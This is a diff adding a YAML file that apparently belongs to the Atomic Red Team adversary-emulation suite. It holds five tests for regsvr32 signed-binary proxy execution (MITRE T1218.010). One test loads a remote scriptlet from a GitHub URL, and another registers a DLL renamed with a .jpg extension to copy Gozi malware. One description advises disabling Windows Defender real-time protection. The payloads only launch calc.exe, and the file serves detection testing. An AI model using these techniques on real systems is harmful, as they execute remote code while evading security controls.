@@ -1,0 +1,110 @@
+technique_id: T1218.010
+name: 'Signed Binary Proxy Execution: Regsvr32'
+platform: windows
+tests:
+- name: Regsvr32 local COM scriptlet execution
+  description: Regsvr32.exe is a command-line program used to register and unregister
+    OLE controls. Upon execution, calc.exe will be launched.
+  command: '#{regsvr32path}\#{regsvr32name} /s /u /i:"#{filename}" scrobj.dll
+
+    '
+  cleanup: ''
+  input_arguments:
+    filename:
+      description: Name of the local file, include path.
+      type: path
+      default: PathToAtomicsFolder\T1218.010\src\RegSvr32.sct
+    regsvr32path:
+      description: Default location of Regsvr32.exe
+      type: path
+      default: C:\Windows\system32
+    regsvr32name:
+      description: Default name of Regsvr32.exe
+      type: string
+      default: regsvr32.exe
+- name: Regsvr32 remote COM scriptlet execution
+  description: 'Regsvr32.exe is a command-line program used to register and unregister
+    OLE controls. This test may be blocked by windows defender; disable
+
+    windows defender real-time protection to fix it. Upon execution, calc.exe will
+    be launched.'
+  command: '#{regsvr32path}\#{regsvr32name} /s /u /i:#{url} scrobj.dll
+
+    '
+  cleanup: ''
+  input_arguments:
+    url:
+      description: URL to hosted sct file
+      type: url
+      default: https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/atomics/T1218.010/src/RegSvr32.sct
+    regsvr32path:
+      description: Default location of Regsvr32.exe
+      type: path
+      default: C:\Windows\system32
+    regsvr32name:
+      description: Default name of Regsvr32.exe
+      type: string
+      default: regsvr32.exe
+- name: Regsvr32 local DLL execution
+  description: Regsvr32.exe is a command-line program used to register and unregister
+    OLE controls. Upon execution, calc.exe will be launched.
+  command: 'IF "%PROCESSOR_ARCHITECTURE%"=="AMD64" (C:\Windows\syswow64\regsvr32.exe
+    /s #{dll_name}) ELSE ( #{regsvr32path}\#{regsvr32name} /s #{dll_name} )
+
+    '
+  cleanup: ''
+  input_arguments:
+    dll_name:
+      description: Name of DLL to Execute, DLL Should export DllRegisterServer
+      type: path
+      default: PathToAtomicsFolder\T1218.010\bin\AllTheThingsx86.dll
+    regsvr32path:
+      description: Default location of Regsvr32.exe
+      type: path
+      default: C:\Windows\system32
+    regsvr32name:
+      description: Default name of Regsvr32.exe
+      type: string
+      default: regsvr32.exe
+- name: Regsvr32 Registering Non DLL
+  description: Replicating observed Gozi maldoc behavior registering a dll with an
+    altered extension
+  command: '#{regsvr32path}\#{regsvr32name} /s #{dll_file}
+
+    '
+  cleanup: '#{regsvr32path}\#{regsvr32name} /U /s #{dll_file}
+
+    '
+  input_arguments:
+    dll_file:
+      description: Path to renamed dll file to be registered
+      type: path
+      default: '%temp%\shell32.jpg'
+    regsvr32path:
+      description: Default location of Regsvr32.exe
+      type: path
+      default: C:\Windows\system32
+    regsvr32name:
+      description: Default name of Regsvr32.exe
+      type: string
+      default: regsvr32.exe
+- name: Regsvr32 Silent DLL Install Call DllRegisterServer
+  description: Regsvr32.exe is a command-line program used to register and unregister
+    OLE controls. Normally, an install is executed with /n to prevent calling DllRegisterServer.
+  command: '#{regsvr32path}\#{regsvr32name} /s /i "#{dll_name}"
+
+    '
+  cleanup: ''
+  input_arguments:
+    dll_name:
+      description: Name of DLL to Install
+      type: string
+      default: PathToAtomicsFolder\T1218.010\bin\AllTheThingsx86.dll
+    regsvr32path:
+      description: Default location of Regsvr32.exe
+      type: string
+      default: C:\Windows\system32
+    regsvr32name:
+      description: Default name of Regsvr32.exe
+      type: string
+      default: regsvr32.exe
